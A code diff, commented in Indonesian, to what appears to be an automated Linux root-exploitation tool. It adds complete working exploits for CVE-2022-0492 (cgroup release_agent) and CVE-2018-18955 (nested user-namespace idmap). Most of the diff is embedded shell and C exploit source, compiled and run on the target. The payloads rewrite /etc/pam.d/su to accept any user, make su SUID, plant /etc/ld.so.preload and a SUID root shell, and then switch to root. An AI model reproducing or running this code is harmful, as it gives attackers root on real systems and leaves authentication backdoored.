@@ -111,6 +111,8 @@ _TMP_PATTERNS = [
     "/tmp/.m70_*",   # M70 paket nf_tables
     "/tmp/.m71_*",   # M71 paket nf_tables
     "/tmp/.m72_*",   # M72 paket nf_tables
+    "/tmp/.m74_*",   # M74 CVE-2022-0492
+    "/tmp/.m75_*",   # M75 CVE-2018-18955
     "/tmp/ovlcap",    # M67 workdir exploit 3493 (dir)
     "/tmp/.dw_*.py",  # M48 DirtyWrap script
     "/tmp/.passwd_backup",  # M9 FUSE passwd backup
@@ -4297,6 +4299,16 @@ _CVE_FIX = {
     "CVE-2023-32233": {"mainline": (6, 4, 0), "stable": {}},
     "CVE-2023-0179": {"mainline": (6, 2, 0), "stable": {}},
     "CVE-2022-34918": {"mainline": (5, 19, 0), "stable": {}},
+    # --- paket Tier-2 (M74-M75): risiko crash NOL ---
+    # 0492: commit 24f60085 (5.17-rc3) + stable
+    "CVE-2022-0492": {"mainline": (5, 17, 0),
+                      "stable": {(4, 9): 301, (4, 14): 266,
+                                 (4, 19): 229, (5, 4): 177,
+                                 (5, 10): 97, (5, 15): 20,
+                                 (5, 16): 6}},
+    # 18955: NVD "4.15.x-4.19.x sebelum 4.19.2"
+    "CVE-2018-18955": {"mainline": (4, 20, 0),
+                       "stable": {(4, 19): 2}},
 }
 
 # RHEL/Rocky/Alma 8.10 (4.18.0-553.N.M): (553,N,M) pertama yang berisi fix.
@@ -106043,6 +106055,791 @@ def try_cve_2022_34918():
     return False
 
 
+# --------------------------------------------------
+# PAKET Tier-2 (M74-M75): self-contained, tanpa lib ekstra,
+# tanpa risiko panic (murni logic/file - risiko crash NOL).
+#   M74 CVE-2022-0492 - cgroup v1 release_agent (shell murni,
+#        kernel menjalankan payload sebagai root via UMH;
+#        probe tulis release_agent jadi gate "sudah fix").
+#   M75 CVE-2018-18955 - nested userns idmap rusak (Jann Horn
+#        via bcoles; 4 berkas C kecil, compile lokal di target).
+#   (M73 Sequoia tidak diambil - butuh ~4GB disk sementara.)
+#   Gate KETAT: _vendor_patched() + rentang versi kernel +
+#   prasyarat hidup (userns, controller cgroup v1, newuidmap
+#   SUID, entry /etc/subuid). Gagal = skip jujur, aman.
+# --------------------------------------------------
+
+
+def _t2_skip(cve, lo, hi):
+    """(True, alasan) kalau method Tier-2 harus dilewati.
+
+    Gate ketat: versi kernel harus di [lo, hi) DAN belum terdeteksi
+    fix di paket/changelog kernel. Prasyarat hidup lain (userns,
+    gcc, controller cgroup, dst) dicek method masing-masing.
+    """
+    if _vendor_patched(cve) is True:
+        return True, "paket/changelog kernel sudah memuat fix %s" % cve
+    st, det = userns_status()
+    if st != "ok":
+        return True, "butuh unpriv user namespace (%s %s)" % (st, det)
+    kv = _kver_tuple()
+    rel = os.uname().release
+    if kv < lo:
+        return True, "kernel %s di bawah rentang terdampak %s" % (rel, cve)
+    if kv >= hi:
+        return True, "kernel %s di atas rentang %s (sudah fix / di luar)" % (rel, cve)
+    return False, "terdampak; userns siap (%s)" % cve
+
+
+# Sumber shell M74: probe + picu release_agent dari userns, payload
+# ditulis oleh kernel (UMH) sebagai root.
+M74_SH = r'''#!/bin/sh
+# CVE-2022-0492 - cgroup v1 release_agent LPE (shell murni, tanpa compile).
+# Kernel memanggil release_agent via UMH sebagai root -> payload menulis
+# proof (uid=0 + M74_ROOT_OK) + patch PAM su agar auto_root_su bisa jalan.
+set -u
+PROOF=/tmp/.m74_proof
+rm -f "$PROOF"
+
+# 1) cari dir yang boleh dieksekusi (UMH butuh exec; /tmp bisa noexec)
+PDIR=""
+for d in /tmp /dev/shm /var/tmp; do
+  t="$d/.m74_xt"
+  if printf '#!/bin/sh\nexit 0\n' > "$t" 2>/dev/null; then
+    chmod 755 "$t" 2>/dev/null
+    if "$t" 2>/dev/null; then
+      PDIR="$d"
+    fi
+    rm -f "$t"
+  fi
+  if [ -n "$PDIR" ]; then
+    break
+  fi
+done
+if [ -z "$PDIR" ]; then
+  echo "[-] semua kandidat dir noexec/tak tertulis - gagal"
+  exit 1
+fi
+CMD="$PDIR/.m74_cmd.sh"
+ESC="$PDIR/.m74_esc.sh"
+echo "[*] payload dir: $PDIR"
+
+cat > "$CMD" <<'PAYEOF'
+#!/bin/sh
+sed -i 's/pam_rootok\.so/pam_permit.so/' /etc/pam.d/su 2>/dev/null
+chmod 4755 /usr/bin/su /bin/su 2>/dev/null
+id > /tmp/.m74_proof 2>&1
+echo M74_ROOT_OK >> /tmp/.m74_proof
+PAYEOF
+chmod 755 "$CMD"
+
+cat > "$ESC" <<'ESCEOF'
+#!/bin/sh
+opt=$1
+cmd=$2
+M=/tmp/.m74_mount
+rm -rf "$M"
+mkdir -p "$M"
+mount -t cgroup -o "$opt" cgroup "$M" 2>/dev/null || exit 1
+# probe ketat: kalau tulis release_agent ditolak -> kernel sudah fix
+if ! : > "$M/release_agent" 2>/dev/null; then
+  umount "$M" 2>/dev/null
+  exit 2
+fi
+mkdir -p "$M/x"
+echo 1 > "$M/x/notify_on_release"
+echo "$cmd" > "$M/release_agent"
+sh -c 'echo $$ > /tmp/.m74_mount/x/cgroup.procs'
+sleep 1
+umount "$M" 2>/dev/null
+exit 0
+ESCEOF
+chmod 755 "$ESC"
+
+# 2) coba controller cgroup v1 sampai ada yang bisa dipakai
+TRIGGERED=0
+for opt in rdma "none,name=smoky" memory pids hugetlb net_cls,net_prio \
+           devices blkio cpu,cpuacct freezer perf_event; do
+  if unshare -Urm --propagation=unchanged "$ESC" "$opt" "$CMD"; then
+    echo "[+] controller cgroup v1 '$opt' - release_agent ditulis + dipicu"
+    TRIGGERED=1
+    break
+  fi
+done
+if [ "$TRIGGERED" != 1 ]; then
+  echo "[-] tak ada controller cgroup v1 (sudah fix / cgroup_no_v1 / v2-only)"
+  rm -rf /tmp/.m74_mount
+  exit 1
+fi
+
+# 3) tunggu UMH menjalankan payload (async)
+i=0
+while [ "$i" -lt 10 ]; do
+  if [ -f "$PROOF" ]; then
+    break
+  fi
+  sleep 1
+  i=$((i+1))
+done
+if [ -f "$PROOF" ]; then
+  echo "[+] release_agent berjalan sebagai root:"
+  cat "$PROOF"
+else
+  echo "[-] proof tidak terbentuk (UMH diblokir / exploit tak cocok)"
+fi
+rm -rf /tmp/.m74_mount
+exit 0
+'''
+
+
+# Sumber C M75 (bcoles/kernel-exploits, GCC terverifikasi; libsubuid
+# diadaptasi: path SUID shell /tmp/sh -> /tmp/.m75_sh).
+M75_SUBUID_SHELL_C = r'''// subuid_shell.c - Linux local root exploit for CVE-2018-18955
+// Exploits broken uid/gid mapping in nested user namespaces.
+// ---
+// Mostly stolen from Jann Horn's exploit:
+// - https://bugs.chromium.org/p/project-zero/issues/detail?id=1712
+// Some code stolen from Xairy's exploits:
+// - https://github.com/xairy/kernel-exploits
+// ---
+// <bcoles@gmail.com>
+// - added auto subordinate id mapping
+// https://github.com/bcoles/kernel-exploits/tree/master/CVE-2018-18955
+
+#define _GNU_SOURCE
+
+#include <unistd.h>
+#include <fcntl.h>
+#include <grp.h>
+#include <pwd.h>
+#include <sched.h>
+#include <stdio.h>
+#include <sys/socket.h>
+#include <sys/un.h>
+#include <sys/wait.h>
+#include <stdarg.h>
+#include <stdlib.h>
+#include <string.h>
+#include <signal.h>
+#include <sys/prctl.h>
+
+#define DEBUG
+
+#ifdef DEBUG
+#  define dprintf printf
+#else
+#  define dprintf
+#endif
+
+char* SUBSHELL = "./subshell";
+
+
+// * * * * * * * * * * * * * * * * * File I/O * * * * * * * * * * * * * * * * *
+
+#define CHUNK_SIZE 1024
+
+int read_file(const char* file, char* buffer, int max_length) {
+  int f = open(file, O_RDONLY);
+  if (f == -1)
+    return -1;
+  int bytes_read = 0;
+  while (1) {
+    int bytes_to_read = CHUNK_SIZE;
+    if (bytes_to_read > max_length - bytes_read)
+      bytes_to_read = max_length - bytes_read;
+    int rv = read(f, &buffer[bytes_read], bytes_to_read);
+    if (rv == -1)
+      return -1;
+    bytes_read += rv;
+    if (rv == 0)
+      return bytes_read;
+  }
+}
+
+static int write_file(const char* file, const char* what, ...) {
+  char buf[1024];
+  va_list args;
+  va_start(args, what);
+  vsnprintf(buf, sizeof(buf), what, args);
+  va_end(args);
+  buf[sizeof(buf) - 1] = 0;
+  int len = strlen(buf);
+
+  int fd = open(file, O_WRONLY | O_CLOEXEC);
+  if (fd == -1)
+    return -1;
+  if (write(fd, buf, len) != len) {
+    close(fd);
+    return -1;
+  }
+  close(fd);
+  return 0;
+}
+
+
+// * * * * * * * * * * * * * * * * * Map * * * * * * * * * * * * * * * * *
+
+int get_subuid(char* output, int max_length) {
+  char buffer[1024];
+  char* path = "/etc/subuid";
+  int length = read_file(path, &buffer[0], sizeof(buffer));
+  if (length == -1)
+    return -1;
+
+  int real_uid = getuid();
+  struct passwd *u = getpwuid(real_uid);
+
+  char needle[1024];
+  sprintf(needle, "%s:", u->pw_name);
+  int needle_length = strlen(needle);
+  char* found = memmem(&buffer[0], length, needle, needle_length);
+  if (found == NULL)
+    return -1;
+
+  int i;
+  for (i = 0; found[needle_length + i] != ':'; i++) {
+    if (i >= max_length)
+      return -1;
+    if ((found - &buffer[0]) + needle_length + i >= length)
+      return -1;
+    output[i] = found[needle_length + i];
+  }
+
+  return 0;
+}
+
+int get_subgid(char* output, int max_length) {
+  char buffer[1024];
+  char* path = "/etc/subgid";
+  int length = read_file(path, &buffer[0], sizeof(buffer));
+  if (length == -1)
+    return -1;
+
+  int real_gid = getgid();
+  struct group *g = getgrgid(real_gid);
+
+  char needle[1024];
+  sprintf(needle, "%s:", g->gr_name);
+  int needle_length = strlen(needle);
+  char* found = memmem(&buffer[0], length, needle, needle_length);
+  if (found == NULL)
+    return -1;
+
+  int i;
+  for (i = 0; found[needle_length + i] != ':'; i++) {
+    if (i >= max_length)
+      return -1;
+    if ((found - &buffer[0]) + needle_length + i >= length)
+      return -1;
+    output[i] = found[needle_length + i];
+  }
+
+  return 0;
+}
+
+
+// * * * * * * * * * * * * * * * * * Main * * * * * * * * * * * * * * * * *
+
+int main(int argc, char** argv) {
+  if (argc > 1) SUBSHELL = argv[1];
+
+  dprintf("[.] starting\n");
+
+  dprintf("[.] setting up namespace\n");
+
+  int sync_pipe[2];
+  char dummy;
+
+  if (socketpair(AF_UNIX, SOCK_STREAM, 0, sync_pipe)) {
+    dprintf("[-] pipe\n");
+    exit(EXIT_FAILURE);
+  }
+
+  pid_t child = fork();
+
+  if (child == -1) {
+    dprintf("[-] fork");
+    exit(EXIT_FAILURE);
+  }
+
+  if (child == 0) {
+    prctl(PR_SET_PDEATHSIG, SIGKILL);
+    close(sync_pipe[1]);
+
+    if (unshare(CLONE_NEWUSER) != 0) {
+      dprintf("[-] unshare(CLONE_NEWUSER)\n");
+      exit(EXIT_FAILURE);
+    }
+
+    if (unshare(CLONE_NEWNET) != 0) {
+      dprintf("[-] unshare(CLONE_NEWNET)\n");
+      exit(EXIT_FAILURE);
+    }
+
+    if (write(sync_pipe[0], "X", 1) != 1) {
+      dprintf("write to sock\n");
+      exit(EXIT_FAILURE);
+    }
+
+    if (read(sync_pipe[0], &dummy, 1) != 1) {
+      dprintf("[-] read from sock\n");
+      exit(EXIT_FAILURE);
+    }
+
+    if (setgid(0)) {
+      dprintf("[-] setgid");
+      exit(EXIT_FAILURE);
+    }
+
+    if (setuid(0)) {
+      printf("[-] setuid");
+      exit(EXIT_FAILURE);
+    }
+
+    execl(SUBSHELL, "", NULL);
+
+    dprintf("[-] executing subshell failed\n");
+  }
+
+  close(sync_pipe[0]);
+
+  if (read(sync_pipe[1], &dummy, 1) != 1) {
+    dprintf("[-] read from sock\n");
+    exit(EXIT_FAILURE);
+  }
+
+  char path[256];
+  sprintf(path, "/proc/%d/setgroups", (int)child);
+
+  if (write_file(path, "deny") == -1) {
+    dprintf("[-] denying setgroups failed\n");
+    exit(EXIT_FAILURE);
+  }
+
+  dprintf("[~] done, namespace sandbox set up\n");
+
+  dprintf("[.] mapping subordinate ids\n");
+  char subuid[64];
+  char subgid[64];
+
+  if (get_subuid(&subuid[0], sizeof(subuid))) {
+    dprintf("[-] couldn't find subuid map in /etc/subuid\n");
+    exit(EXIT_FAILURE);
+  }
+
+  if (get_subgid(&subgid[0], sizeof(subgid))) {
+    dprintf("[-] couldn't find subgid map in /etc/subgid\n");
+    exit(EXIT_FAILURE);
+  }
+
+  dprintf("[.] subuid: %s\n", subuid);
+  dprintf("[.] subgid: %s\n", subgid);
+
+  char cmd[256];
+
+  sprintf(cmd, "newuidmap %d 0 %s 1000", (int)child, subuid);
+  if (system(cmd))  {
+    dprintf("[-] newuidmap failed");
+    exit(EXIT_FAILURE);
+  }
+
+  sprintf(cmd, "newgidmap %d 0 %s 1000", (int)child, subgid);
+  if (system(cmd)) {
+    dprintf("[-] newgidmap failed");
+    exit(EXIT_FAILURE);
+  }
+
+  dprintf("[~] done, mapped subordinate ids\n");
+
+  dprintf("[.] executing subshell\n");
+
+  if (write(sync_pipe[1], "X", 1) != 1) {
+    dprintf("[-] write to sock");
+    exit(EXIT_FAILURE);
+  }
+
+  int status;
+  if (wait(&status) != child) {
+    dprintf("[-] wait");
+    exit(EXIT_FAILURE);
+  }
+
+  return 0;
+}
+'''
+
+M75_SUBSHELL_C = r'''// subshell.c
+// author: Jann Horn
+// source: https://bugs.chromium.org/p/project-zero/issues/detail?id=1712
+
+#define _GNU_SOURCE
+#include <unistd.h>
+#include <grp.h>
+#include <err.h>
+#include <stdio.h>
+#include <fcntl.h>
+#include <sys/socket.h>
+#include <sys/un.h>
+#include <sched.h>
+#include <sys/wait.h>
+
+int main() {
+  int sync_pipe[2];
+  char dummy;
+  if (socketpair(AF_UNIX, SOCK_STREAM, 0, sync_pipe)) err(1, "pipe");
+
+  pid_t child = fork();
+  if (child == -1) err(1, "fork");
+  if (child == 0) {
+    close(sync_pipe[1]);
+    if (unshare(CLONE_NEWUSER)) err(1, "unshare userns");
+    if (write(sync_pipe[0], "X", 1) != 1) err(1, "write to sock");
+
+    if (read(sync_pipe[0], &dummy, 1) != 1) err(1, "read from sock");
+    execl("/bin/bash", "bash", NULL);
+    err(1, "exec");
+  }
+
+  close(sync_pipe[0]);
+  if (read(sync_pipe[1], &dummy, 1) != 1) err(1, "read from sock");
+  char pbuf[100];
+  sprintf(pbuf, "/proc/%d", (int)child);
+  if (chdir(pbuf)) err(1, "chdir");
+  const char *id_mapping = "0 0 1\n1 1 1\n2 2 1\n3 3 1\n4 4 1\n5 5 995\n";
+  int uid_map = open("uid_map", O_WRONLY);
+  if (uid_map == -1) err(1, "open uid map");
+  if (write(uid_map, id_mapping, strlen(id_mapping)) != strlen(id_mapping)) err(1, "write uid map");
+  close(uid_map);
+  int gid_map = open("gid_map", O_WRONLY);
+  if (gid_map == -1) err(1, "open gid map");
+  if (write(gid_map, id_mapping, strlen(id_mapping)) != strlen(id_mapping)) err(1, "write gid map");
+  close(gid_map);
+  if (write(sync_pipe[1], "X", 1) != 1) err(1, "write to sock");
+
+  int status;
+  if (wait(&status) != child) err(1, "wait");
+  return 0;
+}
+'''
+
+M75_ROOTSHELL_C = r'''#include <stdio.h>
+#include <sys/types.h>
+#include <unistd.h>
+int main(void)
+{
+  setuid(0);
+  setgid(0);
+  execl("/bin/bash", "bash", NULL);
+}
+'''
+
+M75_LIBSUBUID_C = r'''#include <unistd.h>
+#include <stdlib.h>
+#include <stdio.h>
+
+void init(void) __attribute__((constructor));                                                             
+
+void __attribute__((constructor)) init() {
+  setuid(0);
+  setgid(0);
+  unlink("/etc/ld.so.preload");
+  system("chown root:root /tmp/.m75_sh");
+  system("chmod u+s /tmp/.m75_sh");
+  _exit(0);
+}
+'''
+
+
+def _t2_18955_cleanup(tag, workdir):
+    """Hapus artefak M75: SUID shell, /lib/libsubuid.so, /etc/ld.so.preload
+    (hanya kalau isinya milik kita), dan workdir compile."""
+    for p in ("/tmp/.%s_sh" % tag, "/lib/libsubuid.so"):
+        try:
+            os.remove(p)
+        except OSError:
+            pass
+    try:
+        with open("/etc/ld.so.preload") as f:
+            if "libsubuid" in f.read():
+                os.remove("/etc/ld.so.preload")
+    except OSError:
+        pass
+    shutil.rmtree(workdir, ignore_errors=True)
+
+
+def _t2_18955_run(tag, timeout=60):
+    """Tulis 4 sumber CVE-2018-18955 -> compile -> rantai ld.so.preload
+    -> SUID shell membaca root_cmd (patch pam + proof).
+
+    Return (ran, out): ran=False -> gagal sebelum rantai dijalankan.
+    """
+    rnd = "%08x" % (os.getpid() ^ int(time.time()))
+    workdir = "/tmp/.%s_%s" % (tag, rnd)
+    proof = "/tmp/.%s_proof" % tag
+    sh_bin = "/tmp/.%s_sh" % tag
+    lib_dst = "/lib/libsubuid.so"
+    preload = "/etc/ld.so.preload"
+    _dirtywrap_cleanup(proof)
+    cc = shutil.which("gcc") or shutil.which("cc")
+    if not cc:
+        return False, "gcc tidak ada"
+    nu = shutil.which("newuidmap")
+    if not nu:
+        return False, "newuidmap tidak ada"
+    try:
+        os.makedirs(workdir)
+        srcs = {
+            "subuid_shell.c": M75_SUBUID_SHELL_C,
+            "subshell.c": M75_SUBSHELL_C,
+            "rootshell.c": M75_ROOTSHELL_C,
+            "libsubuid.c": M75_LIBSUBUID_C,
+        }
+        for name, content in srcs.items():
+            with open(os.path.join(workdir, name), "w",
+                      encoding="utf-8") as f:
+                f.write(content)
+    except OSError as e:
+        shutil.rmtree(workdir, ignore_errors=True)
+        return False, "tulis sumber: %s" % e
+    builds = [
+        (os.path.join(workdir, "subuid_shell"), ["subuid_shell.c"], []),
+        (os.path.join(workdir, "subshell"), ["subshell.c"], []),
+        (sh_bin, ["rootshell.c"], []),
+        (os.path.join(workdir, "libsubuid.so"), ["libsubuid.c"],
+         ["-fPIC", "-shared"]),
+    ]
+    out = ""
+    for bin_path, ss, extra in builds:
+        cmd = ([cc] + list(extra) + ["-o", bin_path] +
+               [os.path.join(workdir, s) for s in ss])
+        try:
+            p = subprocess.run(cmd, stdout=subprocess.PIPE,
+                               stderr=subprocess.STDOUT, cwd=workdir,
+                               timeout=120)
+        except (OSError, subprocess.TimeoutExpired) as e:
+            _t2_18955_cleanup(tag, workdir)
+            return False, "gcc: %s" % e
+        o = (p.stdout or b"").decode(errors="replace")
+        out += o
+        if p.returncode != 0 or not os.path.exists(bin_path):
+            _t2_18955_cleanup(tag, workdir)
+            return False, out
+    root_cmd = ("sed -i 's/pam_rootok\\.so/pam_permit.so/' /etc/pam.d/su 2>/dev/null; "
+                "chmod 4755 /usr/bin/su /bin/su 2>/dev/null; "
+                "id > %s 2>&1; echo %s_ROOT_OK >> %s; exit"
+                % (proof, tag.upper(), proof))
+    # 1) subuid_shell -> nested userns rusak -> bash (stdin) menulis
+    #    /etc/ld.so.preload (kalau kernel sudah fix: gagal, aman).
+    payload = ("cp %s %s; echo %s > %s\n"
+               % (os.path.join(workdir, "libsubuid.so"), lib_dst,
+                  lib_dst, preload))
+    try:
+        p1 = subprocess.Popen(
+            [os.path.join(workdir, "subuid_shell"),
+             os.path.join(workdir, "subshell")],
+            stdin=subprocess.PIPE, stdout=subprocess.PIPE,
+            stderr=subprocess.STDOUT, cwd=workdir, start_new_session=True)
+        try:
+            o1, _ = p1.communicate(payload.encode(), timeout=timeout)
+        except subprocess.TimeoutExpired:
+            try:
+                os.killpg(os.getpgid(p1.pid), signal.SIGKILL)
+            except OSError:
+                p1.kill()
+            try:
+                o1, _ = p1.communicate(timeout=10)
+            except Exception:
+                o1 = b""
+            out += "\n[timeout %ds - subuid_shell dibunuh]" % timeout
+        out += (o1 or b"").decode(errors="replace")
+    except OSError as e:
+        out += "\nrun subuid_shell: %s" % e
+    # 2) picu constructor libsubuid lewat eksekusi SUID newuidmap
+    #    (constructor: unlink preload + chown/chmod SUID shell).
+    try:
+        r = subprocess.run([nu], stdout=subprocess.PIPE,
+                           stderr=subprocess.STDOUT, timeout=15)
+        out += "\n[trigger newuidmap rc=%d]" % r.returncode
+    except (OSError, subprocess.TimeoutExpired) as e:
+        out += "\n[trigger newuidmap: %s]" % e
+    # 3) SUID shell membaca root_cmd -> proof uid=0
+    try:
+        st = os.stat(sh_bin)
+        if (st.st_mode & 0o4000) and st.st_uid == 0:
+            p3 = subprocess.Popen([sh_bin], stdin=subprocess.PIPE,
+                                  stdout=subprocess.PIPE,
+                                  stderr=subprocess.STDOUT,
+                                  start_new_session=True)
+            try:
+                o3, _ = p3.communicate(root_cmd.encode(), timeout=30)
+            except subprocess.TimeoutExpired:
+                try:
+                    os.killpg(os.getpgid(p3.pid), signal.SIGKILL)
+                except OSError:
+                    p3.kill()
+                try:
+                    o3, _ = p3.communicate(timeout=10)
+                except Exception:
+                    o3 = b""
+            out += (o3 or b"").decode(errors="replace")
+        else:
+            out += ("\n[-] %s bukan SUID-root (kernel sudah fix / "
+                    "nested userns tak cocok)" % sh_bin)
+    except OSError as e:
+        out += "\n[shell: %s]" % e
+    _t2_18955_cleanup(tag, workdir)
+    return True, out
+
+
+def try_cve_2022_0492():
+    log("\n[=== METHOD 74: CVE-2022-0492 (cgroup v1 release_agent) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    skip, why = _t2_skip("CVE-2022-0492", (2, 6, 24), (5, 17, 0))
+    if skip:
+        log("[-] CVE-2022-0492 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2022-0492): %s" % why)
+    if not _which_tool("unshare"):
+        log("[-] unshare tidak ada - dilewati")
+        return False
+    if not os.path.isfile("/etc/pam.d/su"):
+        log("[-] /etc/pam.d/su tidak ada - dilewati")
+        return False
+    _oldexp_backup_pam("m74")
+    ran, out = _ovl_sh_run("m74", M74_SH, timeout=240)
+    if not ran:
+        log("[-] jalankan gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    for d in ("/dev/shm", "/var/tmp"):
+        try:
+            for n in os.listdir(d):
+                if n.startswith(".m74_"):
+                    try:
+                        os.remove(os.path.join(d, n))
+                    except OSError:
+                        pass
+        except OSError:
+            pass
+    good = False
+    proof = ""
+    for _ in range(5):
+        good, proof = _oldexp_ok("m74")
+        if good:
+            break
+        time.sleep(1)
+    if good:
+        log("[+++] CVE-2022-0492 sukses - bukti uid=0(root) di /tmp/.m74_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2022-0492 gagal (sudah fix / cgroup v1 tak tersedia / UMH diblokir)")
+    return False
+
+
+def try_cve_2018_18955():
+    log("\n[=== METHOD 75: CVE-2018-18955 (nested userns idmap) ===]")
+    if os.geteuid() == 0:
+        log("[+] already root")
+        _reattach_tty()
+        os.execl("/bin/sh", "sh")
+        return True
+    if not _oldexp_arch_ok("M75"):
+        return False
+    skip, why = _t2_skip("CVE-2018-18955", (4, 15, 0), (4, 20, 0))
+    if skip:
+        log("[-] CVE-2018-18955 - dilewati: %s" % why)
+        return False
+    log("[*] target vulnerable (CVE-2018-18955): %s" % why)
+    if not (shutil.which("gcc") or shutil.which("cc")):
+        log("[-] gcc tidak ada - dilewati")
+        return False
+    nu = _which_tool("newuidmap")
+    ng = _which_tool("newgidmap")
+    if not nu or not ng:
+        log("[-] newuidmap/newgidmap tidak ada - dilewati")
+        return False
+    try:
+        st = os.stat(nu)
+        if not (st.st_mode & 0o4000) or st.st_uid != 0:
+            log("[-] newuidmap bukan SUID-root - dilewati")
+            return False
+    except OSError as e:
+        log("[-] stat newuidmap: %s - dilewati" % e)
+        return False
+    if os.path.exists("/etc/ld.so.preload"):
+        log("[-] /etc/ld.so.preload sudah ada - dilewati (tak mau ganggu config sistem)")
+        return False
+    if not os.path.isfile("/etc/pam.d/su"):
+        log("[-] /etc/pam.d/su tidak ada - dilewati")
+        return False
+    # /tmp harus bisa dieksekusi (SUID shell & lib ada di situ)
+    xt = "/tmp/.m75_xt"
+    noexec = True
+    try:
+        with open(xt, "w") as f:
+            f.write("#!/bin/sh\nexit 0\n")
+        os.chmod(xt, 0o755)
+        r = subprocess.run([xt], stdout=subprocess.DEVNULL,
+                           stderr=subprocess.DEVNULL, timeout=10)
+        noexec = r.returncode != 0
+    except (OSError, subprocess.TimeoutExpired):
+        noexec = True
+    try:
+        os.remove(xt)
+    except OSError:
+        pass
+    if noexec:
+        log("[-] /tmp noexec/tak bisa eksekusi - dilewati")
+        return False
+    # entry subuid/subgid milik user ini (minimal 1000 id)
+    user = ""
+    try:
+        r = subprocess.run(["id", "-un"], stdout=subprocess.PIPE,
+                           stderr=subprocess.DEVNULL, timeout=10)
+        user = (r.stdout or b"").decode(errors="replace").strip()
+    except (OSError, subprocess.TimeoutExpired):
+        user = ""
+    sub_ok = bool(user)
+    if sub_ok:
+        for p in ("/etc/subuid", "/etc/subgid"):
+            hit = False
+            try:
+                with open(p) as f:
+                    for line in f:
+                        bits = line.rstrip("\n").split(":")
+                        if (len(bits) >= 3 and bits[0] == user
+                                and bits[1].isdigit()
+                                and int(bits[2]) >= 1000):
+                            hit = True
+                            break
+            except (OSError, ValueError):
+                hit = False
+            if not hit:
+                sub_ok = False
+                break
+    if not sub_ok:
+        log("[-] /etc/subuid + /etc/subgid tak punya entry >=1000 id "
+            "untuk user ini - dilewati")
+        return False
+    _oldexp_backup_pam("m75")
+    ran, out = _t2_18955_run("m75", timeout=60)
+    if not ran:
+        log("[-] build/exploit gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out)
+    good, proof = _oldexp_ok("m75")
+    if good:
+        log("[+++] CVE-2018-18955 sukses - bukti uid=0(root) di /tmp/.m75_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2018-18955 gagal (kernel mungkin sudah fix / nested userns tak cocok)")
+    return False
+
+
 def main():
     log("=" * 55)
     log("  SuperSmoky & Leviathan Perfect Hunter")
@@ -106169,6 +106966,8 @@ def main():
         ("M70", try_cve_2023_32233, True, False),
         ("M71", try_cve_2023_0179, True, False),
         ("M72", try_cve_2022_34918, True, False),
+        ("M74", try_cve_2022_0492, True, False),
+        ("M75", try_cve_2018_18955, True, False),
     ]
     for name, fn, needs_suid, needs_cf in methods:
         if needs_suid and suid_blockers:
